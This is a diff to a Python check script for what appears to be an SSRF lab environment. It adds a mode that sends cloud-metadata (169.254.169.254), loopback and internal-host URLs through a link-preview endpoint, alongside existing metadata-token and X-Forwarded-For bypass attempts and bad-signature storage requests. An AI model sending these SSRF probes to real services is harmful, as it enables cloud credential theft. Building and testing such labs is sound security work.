@@ -2,6 +2,7 @@
 
   MODE=cloud   on <project>_cloud: metadata token rule and bucket policy, bypassing the link preview.
   MODE=default on <project>_default: the webhook decoy refuses internal targets; internal names don't resolve.
+  MODE=probes  on <project>_default: generic SSRF probes through the preview (169.254.169.254, loopback, ...).
 Prints no flag values (only whether one is present).
 """
 import hashlib
@@ -27,7 +28,7 @@ def show(label, r):
 if mode == "cloud":
     show("metadata GET user-data, no token", requests.get(f"{M}/latest/user-data", timeout=5))
     show("metadata PUT token with X-Forwarded-For", requests.put(
-        f"{M}/latest/api/token", headers={"X-Skyforge-Metadata-Token-TTL-Seconds": "60", "X-Forwarded-For": "10.0.0.1"}, timeout=5))
+        f"{M}/latest/api/token", headers={"X-Skyforge-Metadata-Token-TTL-Seconds": "60", "X-Forwarded-For": "192.0.2.10"}, timeout=5))
     tok = requests.put(f"{M}/latest/api/token", headers={"X-Skyforge-Metadata-Token-TTL-Seconds": "60"}, timeout=5).text
     h = {"X-Skyforge-Metadata-Token": tok}
     show("metadata GET user-data, with token", requests.get(f"{M}/latest/user-data", headers=h, timeout=5))
@@ -43,6 +44,14 @@ if mode == "cloud":
                                           "X-Sky-Expires": exp, "X-Sky-Signature": sig})
     show("storage list public-assets, signed", requests.get(signed("/public-assets/"), timeout=5))
     show("storage get break-glass, bad signature", requests.get(signed("/skyforge-backups/ops/break-glass.txt", "wrong"), timeout=5))
+elif mode == "probes":  # what a generic scanner sees through the preview (D1-8 notes in lab.yaml)
+    for url in ("http://169.254.169.254/latest/meta-data/", "http://127.0.0.1:8080/healthz", "http://web:8080/",
+                "http://metadata.skyforge.internal/latest/meta-data/"):
+        t0 = time.time()
+        r = requests.post("http://web:8080/preview", json={"url": url}, timeout=30)
+        body = r.json()
+        shown = body.get("error") or f"status={body.get('status')} text={body.get('text', '')[:60]!r}"
+        print(f"preview {url}: HTTP {r.status_code} in {time.time() - t0:.1f}s | {shown}")
 else:
     for host in ("metadata.skyforge.internal", "storage.skyforge.internal"):
         try:
